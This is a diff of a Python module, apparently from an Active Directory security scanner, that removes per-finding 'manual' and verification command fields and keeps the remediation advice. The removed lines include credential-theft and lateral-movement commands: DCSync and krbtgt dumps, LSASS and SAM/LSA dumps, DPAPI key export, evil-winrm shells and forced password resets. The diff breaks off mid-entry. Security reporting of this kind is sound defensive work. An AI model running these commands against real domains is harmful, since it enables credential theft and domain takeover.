-            "Get-ADObject -Identity (Get-ADDomain).DistinguishedName -Properties "
-            "ms-DS-MachineAccountQuota | Select-Object ms-DS-MachineAccountQuota\n"
-            "# A quota of 0 removes the account-creation prerequisite."
-        ),
-        "verify_linux": (
-            "Read the machine-account quota (the noPac prerequisite) without "
-            "exploiting:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -M maq\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/kerberos/samaccountname-spoofing"
-        ),
         "remediation": (
             "Apply the November 2021 cumulative updates (KB5008102, KB5008380, "
             "KB5008602) on all domain controllers so CVE-2021-42278 and "
             "CVE-2021-42287 are fixed.",
             "Set ms-DS-MachineAccountQuota to 0 so ordinary users cannot create "
             "the machine account the attack depends on (Set-ADDomain -Identity "
-            "<domain> -Replace @{{'ms-DS-MachineAccountQuota'=0}}); delegate "
+            "<domain> -Replace @{'ms-DS-MachineAccountQuota'=0}); delegate "
             "computer creation to a defined admin group instead.",
             "Audit machine-account creations and sAMAccountName changes (Event IDs "
             "4741 and 4781) so a spoofing attempt is detected.",
@@ -6187,26 +5850,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "target (a bluescreen) if it fails, which makes it disruptive against "
             "production systems. It remains present wherever legacy SMBv1 has not "
             "been removed."
-        ),
-        "manual": (
-            "# Non-destructive detection of the SMBv1 vulnerability:\n"
-            "nxc smb {target_hostname} -u '' -p '' -M ms17-010\n"
-            "#   (or)  nmap -p445 --script smb-vuln-ms17-010 {target}\n"
-            "# Weaponised exploitation risks crashing the target (kernel memory "
-            "corruption) coordinate with the client before running any exploit."
-        ),
-        "verify_windows": (
-            "Confirm the MS17-010 patch is installed and, more decisively, that "
-            "SMBv1 is disabled (removing the vulnerable protocol entirely):\n"
-            "Get-HotFix -Id KB4013389 -ErrorAction SilentlyContinue\n"
-            "Get-WindowsOptionalFeature -Online -FeatureName SMB1Protocol |\n"
-            "  Select-Object FeatureName, State\n"
-            "Get-SmbServerConfiguration | Select-Object EnableSMB1Protocol"
-        ),
-        "verify_linux": (
-            "Run the non-destructive EternalBlue check (no exploitation):\n"
-            "nmap -p445 --script smb-vuln-ms17-010 {target_hostname}\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/smb"
         ),
         "remediation": (
             "Disable and remove SMBv1 on every host (Disable-WindowsOptionalFeature "
@@ -6241,30 +5884,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "Loading a driver into a live SYSTEM service is disruptive and can "
             "destabilize the host, so ADscan reports the exposure but does not "
             "execute it."
-        ),
-        "manual": (
-            "# Non-destructive check that the spooler is running and remotely "
-            "reachable:\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -M spooler\n"
-            "#   (or)  rpcdump.py '{domain}/<user>:<password>@{target_hostname}' | grep -i "
-            "'MS-RPRN\\|spoolss'\n"
-            "# Weaponised exploitation loads a driver into a SYSTEM service and is "
-            "disruptive; coordinate with the client before running any exploit."
-        ),
-        "verify_windows": (
-            "Confirm the spooler is disabled where possible, the CVE-2021-34527 "
-            "patch is applied, and the point-and-print hardening is set:\n"
-            "Get-Service Spooler | Select-Object Name, Status, StartType\n"
-            "Get-HotFix | Where-Object { $_.InstalledOn -ge (Get-Date "
-            "'2021-07-06') }\n"
-            "Get-ItemProperty 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows NT\\"
-            "Printers\\PointAndPrint' -ErrorAction SilentlyContinue"
-        ),
-        "verify_linux": (
-            "Non-destructive check that the target still exposes the spooler "
-            "interface (no exploitation):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -M spooler\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/print-spooler-service"
         ),
         "remediation": (
             "Disable the Print Spooler service on every server that does not need "
@@ -6306,29 +5925,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "GPO-pushed 'workstation admins' group), which is why a single "
             "over-broad group can expose hundreds of machines at once."
         ),
-        "manual": (
-            "# Prove local admin by executing as SYSTEM (pick the quietest transport):\n"
-            "impacket-wmiexec -k -no-pass {domain}/<user>@{target_hostname}   # WMI, Event 4688\n"
-            "#   (or)  impacket-psexec {domain}/<user>:<password>@{target_hostname}   # SCM service, Event 7045 (loud)\n"
-            "# Confirm admin + harvest secrets from a low-noise probe:\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}   # a 'Pwn3d!' marker == local admin\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --sam --lsa"
-        ),
-        "verify_windows": (
-            "List the local Administrators group on {target} and expand nested "
-            "domain groups to see who is effectively an admin:\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock "
-            "{ Get-LocalGroupMember -Group 'Administrators' }\n"
-            "# Trace a domain group that is nested into local Administrators via GPO:\n"
-            "Get-ADGroupMember -Identity '{source_group}' -Recursive |\n"
-            "  Select-Object name, objectClass"
-        ),
-        "verify_linux": (
-            "Confirm the admin relationship without dumping anything: the 'Pwn3d!' "
-            "marker is printed only when the account is a local administrator:\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/lateral-movement"
-        ),
         "remediation": (
             "Enumerate the effective local administrators on the host and remove every principal that does not require them: Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalGroupMember -Group 'Administrators' }.",
             "Replace broad, GPO-pushed 'all workstation admins' groups with narrowly-scoped, per-tier groups so a single group cannot make one account admin on hundreds of machines; audit the nesting with Get-ADGroupMember -Recursive.",
@@ -6355,27 +5951,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "Admin mode is not enforced, the interactive credentials are recoverable, "
             "making a single RDP foothold a pivot for credential theft and onward "
             "lateral movement."
-        ),
-        "manual": (
-            "# Confirm RDP is reachable and the account can log on interactively:\n"
-            "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == interactive logon allowed\n"
-            "# Open the session from a Linux vantage:\n"
-            "xfreerdp /v:{target_hostname} /u:<user> /p:<password> /d:{domain} /cert:ignore"
-        ),
-        "verify_windows": (
-            "List who may log on via RDP: the local Remote Desktop Users group "
-            "plus anyone in local Administrators:\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock "
-            "{ Get-LocalGroupMember -Group 'Remote Desktop Users' }\n"
-            "# Confirm the RDP service is enabled and check whether NLA is required:\n"
-            "Get-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\Terminal Server' "
-            "-Name fDenyTSConnections"
-        ),
-        "verify_linux": (
-            "Non-destructive check that the account is permitted an interactive RDP "
-            "logon (no session opened):\n"
-            "nxc rdp {target_hostname} -u <user> -p <password> -d {domain}\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/lateral-movement"
         ),
         "remediation": (
             "Review the Remote Desktop Users group on the host and remove principals that do not need interactive access: Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalGroupMember -Group 'Remote Desktop Users' }.",
@@ -6404,29 +5979,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "pivot to the next host without dropping a service or a binary the way "
             "noisier techniques do."
         ),
-        "manual": (
-            "# Confirm WinRM access and command execution:\n"
-            "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == remote exec allowed\n"
-            "nxc winrm {target_hostname} -u <user> -p <password> -d {domain} -x 'whoami /all'\n"
-            "# Or open an interactive remote shell:\n"
-            "evil-winrm -i {target_hostname} -u <user> -p <password>"
-        ),
-        "verify_windows": (
-            "List who may connect over WinRM: the local Remote Management Users "
-            "group plus local Administrators:\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock "
-            "{ Get-LocalGroupMember -Group 'Remote Management Users' }\n"
-            "# Confirm the WinRM service is listening and inspect the endpoint ACL:\n"
-            "Test-WSMan -ComputerName {target_hostname}\n"
-            "Get-PSSessionConfiguration -Name Microsoft.PowerShell | "
-            "Select-Object -ExpandProperty Permission"
-        ),
-        "verify_linux": (
-            "Non-destructive check that the account is permitted a WinRM session "
-            "(no command run):\n"
-            "nxc winrm {target_hostname} -u <user> -p <password> -d {domain}\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/lateral-movement"
-        ),
         "remediation": (
             "Audit the Remote Management Users group on the host and remove principals that do not need remote PowerShell: Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalGroupMember -Group 'Remote Management Users' }.",
             "Restrict the PowerShell endpoint permission (Get-PSSessionConfiguration | Set-PSSessionConfiguration) to the specific administration group, and prefer constrained (JEA) session configurations that expose only the cmdlets a role needs.",
@@ -6453,25 +6005,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "baselines service creation. The prerequisite is the same as most "
             "member-server code execution: administrative access on the target, "
             "reachable over RPC (TCP 135 plus the dynamic port range)."
-        ),
-        "manual": (
-            "# Execute a command through a DCOM object on the target (admin required):\n"
-            "impacket-dcomexec -object MMC20 {domain}/<user>:<password>@{target_hostname} 'whoami'\n"
-            "#   (or)  impacket-dcomexec -object ShellWindows -k -no-pass {domain}/<user>@{target_hostname} 'whoami'"
-        ),
-        "verify_windows": (
-            "Confirm the account is a local admin (the prerequisite) and inspect "
-            "the DCOM launch/activation ACL on the target:\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock "
-            "{ Get-LocalGroupMember -Group 'Administrators' }\n"
-            "# Review DCOM defaults and per-AppID permissions with the DCOM Config UI:\n"
-            "dcomcnfg   # Component Services > Computers > My Computer > COM Security"
-        ),
-        "verify_linux": (
-            "Confirm remote code-execution reach over the target (admin marker), "
-            "read-only:\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == exec-capable\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/dcom"
         ),
         "remediation": (
             "Remove unnecessary local administrator rights on the host (the prerequisite for DCOM execution): Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalGroupMember -Group 'Administrators' }.",
@@ -6506,27 +6039,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
         # ``computer -> user`` (the host holds the user's session). The commands
         # used {target_hostname}, which named the user's host field (empty for a
         # user) and printed ``<target-hostname>`` where the scan knew the host.
-        "manual": (
-            "# Enumerate active sessions to find which privileged user is logged on:\n"
-            "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users\n"
-            "# With admin on the host, register a task under that user's session to\n"
-            "# impersonate them (Task Scheduler RPC over SMB):\n"
-            "impacket-atexec -k -no-pass {domain}/<user>@{source_hostname} 'whoami'"
-        ),
-        "verify_windows": (
-            "List the interactive sessions on the host to confirm a higher-tier "
-            "account is logged on:\n"
-            "Invoke-Command -ComputerName {source_hostname} -ScriptBlock "
-            "{ query user }\n"
-            "# Or enumerate logon sessions and their principals:\n"
-            "Get-CimInstance -ClassName Win32_LoggedOnUser -ComputerName {source_hostname} |\n"
-            "  Select-Object Antecedent"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of who is currently logged on to the host:\n"
-            "nxc smb {source_hostname} -u <user> -p <password> -d {domain} --loggedon-users\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/impersonation"
-        ),
         "remediation": (
             "Enforce tier separation (ESAE): a higher-tier account must never log on interactively to a lower-tier host (a Tier 0 account to a Tier 1/Tier 2 host, or a Tier 1 admin to a Tier 2 workstation), so its session and cached credentials are never exposed where a lower-tier compromise can reach them.",
             "Add the exposed higher-tier accounts to the Protected Users group, which prevents credential caching and delegation of those accounts on the hosts they touch.",
@@ -6553,27 +6065,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "'someone privileged is logged on here' into 'I am now acting as that "
             "someone'. The technique is a standard lateral-movement / privilege-"
             "inheritance step once a member server is under control."
-        ),
-        "manual": (
-            "# Register + run a task under the target host (Task Scheduler RPC over SMB):\n"
-            "impacket-atexec -k -no-pass {domain}/<user>@{target_hostname} 'whoami'\n"
-            "#   (or, to impersonate a specific logged-on user's session, schtasks the\n"
-            "#    task with that session's principal once admin is established)"
-        ),
-        "verify_windows": (
-            "Inspect scheduled tasks on the host and the principal each runs as: "
-            "a task bound to a user session that no admin created is suspicious:\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock "
-            "{ Get-ScheduledTask | Select-Object TaskName, "
-            "@{n='RunAs';e={$_.Principal.UserId}} }\n"
-            "# Confirm who is logged on (the impersonation target):\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { query user }"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of logged-on users (the impersonation targets) "
-            "on the host:\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --loggedon-users\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/impersonation"
         ),
         "remediation": (
             "Restrict local administrator rights on the host (the prerequisite): Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalGroupMember -Group 'Administrators' }, removing every principal that does not require them.",
@@ -6604,27 +6095,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "granted to any other principal on the domain head is a serious "
             "misconfiguration."
         ),
-        "manual": (
-            "# With the replication rights, replicate a specific account's secrets:\n"
-            "impacket-secretsdump -k -no-pass -just-dc-user <target-account> {domain}/<user>@<dc_fqdn>\n"
-            "#   (or the whole directory)  impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}"
-        ),
-        "verify_windows": (
-            "Read the domain head's ACL and list every principal granted the "
-            "Get-Changes replication right: only DCs/DA/EA should appear:\n"
-            '(Get-Acl "AD:$((Get-ADDomain).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ObjectType -eq "
-            "'1131f6aa-9c07-11d1-f79f-00c04fc2dcd2' } |\n"
-            "  Select-Object IdentityReference, ActiveDirectoryRights\n"
-            "# (GUID 1131f6aa-... = DS-Replication-Get-Changes)"
-        ),
-        "verify_linux": (
-            "Enumerate who holds the replication rights over the domain object "
-            "(read-only ACL analysis):\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {domain_dn} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync"
-        ),
         "remediation": (
             "List every principal holding the replication rights on the domain object and remove any that is not a Domain Controller: (Get-Acl \"AD:$((Get-ADDomain).DistinguishedName)\").Access | Where-Object { $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' }.",
             'Revoke the delegated ACE with dsacls on the domain head (dsacls "{target_dn}" /R "{source_identity}") so only the built-in Domain Controllers group, Domain Admins, and Enterprise Admins retain Get-Changes / Get-Changes-All.',
@@ -6652,28 +6122,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "Tickets). This right is meant to exist only on Domain Controllers, "
             "Domain Admins, and Enterprise Admins, so its presence on any other "
             "principal is the highest-severity ACL finding on the domain head."
-        ),
-        "manual": (
-            "# Full DCSync of the directory (both rights present):\n"
-            "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}\n"
-            "#   (target only krbtgt for a Golden Ticket key)\n"
-            "impacket-secretsdump -k -no-pass -just-dc-user krbtgt {domain}/<user>@<dc_fqdn>"
-        ),
-        "verify_windows": (
-            "List principals granted the Get-Changes-All replication right on the "
-            "domain head: only DCs/DA/EA should appear:\n"
-            '(Get-Acl "AD:$((Get-ADDomain).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ObjectType -eq "
-            "'1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } |\n"
-            "  Select-Object IdentityReference, ActiveDirectoryRights\n"
-            "# (GUID 1131f6ad-... = DS-Replication-Get-Changes-All)"
-        ),
-        "verify_linux": (
-            "Enumerate who holds the Get-Changes-All right over the domain object "
-            "(read-only ACL analysis):\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {domain_dn} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync"
         ),
         "remediation": (
             "Enumerate every principal holding Get-Changes-All on the domain object and remove any that is not a Domain Controller: (Get-Acl \"AD:$((Get-ADDomain).DistinguishedName)\").Access | Where-Object { $_.ObjectType -eq '1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' }.",
@@ -6704,28 +6152,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "delegation of it to any other principal is a misconfiguration to "
             "correct."
         ),
-        "manual": (
-            "# With all replication rights, a directory dump can also return the\n"
-            "# filtered-set attributes (e.g. LAPS) alongside account hashes:\n"
-            "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}\n"
-            "#   (LAPS password attribute is exposed to the same replication reach)"
-        ),
-        "verify_windows": (
-            "List who holds the Get-Changes-In-Filtered-Set right on the domain "
-            "head: only Domain Controllers should:\n"
-            '(Get-Acl "AD:$((Get-ADDomain).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ObjectType -eq "
-            "'89e95b76-444d-4c62-991a-0facbeda640c' } |\n"
-            "  Select-Object IdentityReference, ActiveDirectoryRights\n"
-            "# (GUID 89e95b76-... = DS-Replication-Get-Changes-In-Filtered-Set)"
-        ),
-        "verify_linux": (
-            "Read-only ACL analysis of who holds the filtered-set replication right "
-            "over the domain object:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {domain_dn} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/dcsync"
-        ),
         "remediation": (
             "Enumerate every principal granted DS-Replication-Get-Changes-In-Filtered-Set on the domain object and remove any non-Domain-Controller: (Get-Acl \"AD:$((Get-ADDomain).DistinguishedName)\").Access | Where-Object { $_.ObjectType -eq '89e95b76-444d-4c62-991a-0facbeda640c' }.",
             "Revoke the delegated ACE with dsacls on the domain head so the filtered-set replication right is restricted to Domain Controllers alongside the other two replication rights.",
@@ -6753,24 +6179,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "credential that unlocks further lateral movement, and the "
             "machine-account key enables Kerberos actions as the host. The "
             "prerequisite is administrative (SYSTEM) access on the target."
-        ),
-        "manual": (
-            "# Read LSA secrets remotely (recovers service-account + machine-account keys):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --lsa\n"
-            "#   (or, Kerberos-only)  impacket-secretsdump -k -no-pass {domain}/<user>@<target-fqdn>"
-        ),
-        "verify_windows": (
-            "Confirm the account is a local admin (the prerequisite) and inspect "
-            "which services run as a domain account (whose passwords are stored as "
-            "LSA secrets):\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-CimInstance "
-            "Win32_Service | Where-Object { $_.StartName -like '*\\\\*' } |\n"
-            "  Select-Object Name, StartName }"
-        ),
-        "verify_linux": (
-            "Confirm admin reach over the host (read-only marker, no dump):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == LSA-dump-capable\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/sam-and-lsa-secrets"
         ),
         "remediation": (
             "Inventory services running under domain accounts on the host (Get-CimInstance Win32_Service | Where-Object { $_.StartName -like '*\\*' }) and migrate them to Group Managed Service Accounts (gMSA), whose passwords are managed by the domain and never stored as recoverable LSA secrets.",
@@ -6800,23 +6208,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "by giving every machine a different, rotated password. The prerequisite is "
             "administrative (SYSTEM) access on the target."
         ),
-        "manual": (
-            "# Read the SAM + SYSTEM hives remotely and parse local hashes:\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain} --sam\n"
-            "#   (or, Kerberos-only)  impacket-secretsdump -k -no-pass {domain}/<user>@<target-fqdn>"
-        ),
-        "verify_windows": (
-            "Confirm the account is a local admin (the prerequisite) and check whether "
-            "the host's local administrator password is managed and unique:\n"
-            "Get-LapsADPassword -Identity {target_identity} -AsPlainText\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-LocalUser |\n"
-            "  Select-Object Name, Enabled, PasswordLastSet }"
-        ),
-        "verify_linux": (
-            "Confirm admin reach over the host (read-only marker, no dump):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == SAM-dump-capable\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/sam-and-lsa-secrets"
-        ),
         "remediation": (
             "Deploy Windows LAPS so every machine holds a different, automatically rotated local administrator password, and confirm coverage per host with Get-LapsADPassword -Identity <computer>; a recovered hash then opens one machine instead of the fleet.",
             "Audit the local accounts that exist on the host (Get-LocalUser | Select-Object Name, Enabled, PasswordLastSet), disable the ones nobody uses, and keep the built-in Administrator disabled where it is not required.",
@@ -6845,25 +6236,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "reading LSA secrets from the registry, DPAPI offline, or fetching "
             "gMSA/LAPS material over the directory. The prerequisite is "
             "administrative (SYSTEM) access on the target."
-        ),
-        "manual": (
-            "# Dump LSASS and parse credentials remotely (SYSTEM required):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain} -M lsassy\n"
-            "#   (or, obtain a dump and parse offline with an LSASS parser)"
-        ),
-        "verify_windows": (
-            "Confirm the account is a local admin (the prerequisite) and check "
-            "whether LSASS is protected (RunAsPPL) and Credential Guard is enabled: "
-            "both harden this path:\n"
-            "Get-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\Lsa' "
-            "-Name RunAsPPL -ErrorAction SilentlyContinue\n"
-            "Get-CimInstance -ClassName Win32_DeviceGuard -Namespace "
-            "root\\Microsoft\\Windows\\DeviceGuard"
-        ),
-        "verify_linux": (
-            "Confirm admin reach over the host (read-only marker, no dump):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == LSASS-dump-capable\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/lsass"
         ),
         "remediation": (
             "Enable LSA Protection (RunAsPPL) via GPO (Computer Configuration > Policies > Administrative Templates > System > Local Security Authority) so LSASS runs as a protected process and its memory cannot be read by ordinary admin tooling.",
@@ -6895,26 +6267,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "host holding the profile (or the domain backup key for the domain-wide "
             "route)."
         ),
-        "manual": (
-            "# Recover the domain DPAPI backup key (needs DA-level rights on the DC):\n"
-            "impacket-dpapi backupkeys -t {domain}/<user>:<password>@{dc_ip} --export\n"
-            "# Decrypt a user's master key, then a credential/vault blob:\n"
-            "impacket-dpapi masterkey -file <masterkey_file> -pvk <backupkey.pvk>\n"
-            "impacket-dpapi credential -file <credential_blob> -key <decrypted_masterkey>"
-        ),
-        "verify_windows": (
-            "Confirm the account is a local admin (the prerequisite) and locate the "
-            "DPAPI master keys and credential blobs in a user profile:\n"
-            "Invoke-Command -ComputerName {target_hostname} -ScriptBlock { Get-ChildItem "
-            '"$env:APPDATA\\Microsoft\\Protect" -Recurse -Force }\n'
-            "# The domain DPAPI backup key lives on the DC and is DA-protected."
-        ),
-        "verify_linux": (
-            "Confirm admin reach over the host holding the profile (read-only "
-            "marker, no decryption):\n"
-            "nxc smb {target_hostname} -u <user> -p <password> -d {domain}   # 'Pwn3d!' == DPAPI-reachable\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/credentials/dumping/dpapi"
-        ),
         "remediation": (
             "Protect the domain DPAPI backup key: it is stored on the domain controllers and decrypts every domain user's DPAPI secrets, so treat its exposure as domain-wide credential compromise and restrict DA-level access to DCs.",
             "Discourage storing recoverable secrets in DPAPI-protected stores where possible: disable browser password saving via policy and prefer an enterprise secret manager for service credentials.",
@@ -6942,27 +6294,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "and pivoting onward. Because the password is stored in the directory, "
             "no code execution on the target is needed: a single over-permissive "
             "read ACE turns directory access into host compromise."
-        ),
-        "manual": (
-            "# Read the LAPS local-admin password from the computer object (legacy LAPS):\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps\n"
-            "#   (or) bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {target} --attr ms-Mcs-AdmPwd"
-        ),
-        "verify_windows": (
-            "List which principals can READ the LAPS password attribute on the "
-            "computer object: only sanctioned admins should:\n"
-            '(Get-Acl "AD:$((Get-ADComputer {target_identity}).DistinguishedName)").Access |\n'
-            "  Where-Object { $_.ActiveDirectoryRights -match 'ReadProperty' } |\n"
-            "  Select-Object IdentityReference, ActiveDirectoryRights, ObjectType\n"
-            "# Or confirm the attribute is populated:\n"
-            "Get-ADComputer {target_identity} -Properties ms-Mcs-AdmPwd, msLAPS-Password"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of who can read the LAPS attribute (no password "
-            "retrieved):\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/dacl/read-laps-password"
         ),
         "remediation": (
             "Review the read ACL on the LAPS password attribute for the computer object and remove every principal that is not a sanctioned administrator: Find-AdmPwdExtendedRights -Identity <OU> (legacy LAPS) or Find-LapsADExtendedRights -Identity <OU> (Windows LAPS).",
@@ -6992,27 +6323,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "a privileged account it is a direct escalation. The prerequisite is "
             "control over an RODC's krbtgt secret and reachability to a writable DC."
         ),
-        "manual": (
-            "# With a forged RODC golden ticket in the ccache, request the Key List\n"
-            "# data (NT hash) for a target account from a writable DC:\n"
-            "impacket-getST -k -no-pass -key-list {domain}/{target_identity}\n"
-            "#   (the RODC-scoped ticket must already be present, e.g. KRB5CCNAME set)"
-        ),
-        "verify_windows": (
-            "Inspect the RODC's password-replication policy: which accounts' "
-            "secrets the RODC is allowed to cache is what bounds this attack:\n"
-            "Get-ADDomainControllerPasswordReplicationPolicy -Identity <RODC> "
-            "-Allowed\n"
-            "# Confirm the per-RODC krbtgt account and its key material:\n"
-            "Get-ADUser -Filter 'name -like \"krbtgt_*\"' -Properties "
-            "msDS-KrbTgtLinkBl"
-        ),
-        "verify_linux": (
-            "Read-only enumeration of the RODC krbtgt accounts (no ticket forged):\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} "
-            "--query '(name=krbtgt_*)' 'name'\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/kerberos/kerberos-key-list-attack"
-        ),
         "remediation": (
             "Harden every RODC's password-replication policy: keep the Allowed list minimal and never permit an RODC to cache Tier-0 account secrets (Get-ADDomainControllerPasswordReplicationPolicy -Identity <RODC> -Allowed / -Denied).",
             "Treat a compromised RODC as compromise of every account whose secret it was allowed to cache: rotate those account passwords and the per-RODC krbtgt account (msDS-KrbTgtLink) after any RODC compromise.",
@@ -7040,28 +6350,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "descriptor. Unexpected ownership of a sensitive object (a privileged "
             "user, a computer, an OU, or the domain head) is a direct control "
             "finding."
-        ),
-        "manual": (
-            "# Grant yourself full control over the object you own, then abuse it:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "add genericAll {target_identity} <user>\n"
-            "#   (or, using the ACE editor)  dacledit.py -action write -rights FullControl "
-            "-principal <user> -target {target} {domain}/<user>:<password>"
-        ),
-        "verify_windows": (
-            "Read the owner of the object's security descriptor: an unexpected "
-            "owner is the finding:\n"
-            "{target_dn_resolution}\n"
-            '(Get-Acl "AD:$dn").Owner\n'
-            "# Or, directly:\n"
-            "Get-ADObject -Identity '$dn' -Properties nTSecurityDescriptor |\n"
-            "  ForEach-Object { $_.nTSecurityDescriptor.Owner }"
-        ),
-        "verify_linux": (
-            "Read-only lookup of the object's owner via its security descriptor:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "get object {target_identity} --attr nTSecurityDescriptor\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/dacl"
         ),
         "remediation": (
             "Read the object's owner and, where it is wrong, reset it to the correct administrative principal: Set-Acl on the AD path after building an owner with $acl.SetOwner([System.Security.Principal.NTAccount]'{netbios_domain}\\Domain Admins'), or dsacls \"{target_dn}\" /takeownership.",
@@ -7093,30 +6381,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "type, but in every case AllExtendedRights over a privileged object is a "
             "direct path to controlling it."
         ),
-        "manual": (
-            "# Target USER. Reset the password using the extended right:\n"
-            "bloodyAD --host {dc_ip} -d {domain} -u <user> -p <password> "
-            "set password {target_identity} 'Newp@ss123!'\n"
-            "# Target COMPUTER. Read its LAPS local-admin password:\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -d {domain} --module laps\n"
-            "# Target DOMAIN object. The set includes the replication rights (DCSync):\n"
-            "impacket-secretsdump -just-dc {domain}/<user>:<password>@{dc_ip}"
-        ),
-        "verify_windows": (
-            "List the ACEs that grant All-Extended-Rights (ObjectType all-zeros GUID "
-            "with the ExtendedRight bit) over the object:\n"
-            "{target_dn_resolution}\n"
-            '(Get-Acl "AD:$dn").Access |\n'
-            "  Where-Object { $_.ActiveDirectoryRights -match 'ExtendedRight' -and "
-            "$_.ObjectType -eq '00000000-0000-0000-0000-000000000000' } |\n"
-            "  Select-Object IdentityReference, ActiveDirectoryRights"
-        ),
-        "verify_linux": (
-            "Read-only ACL analysis of who holds extended rights over the object:\n"
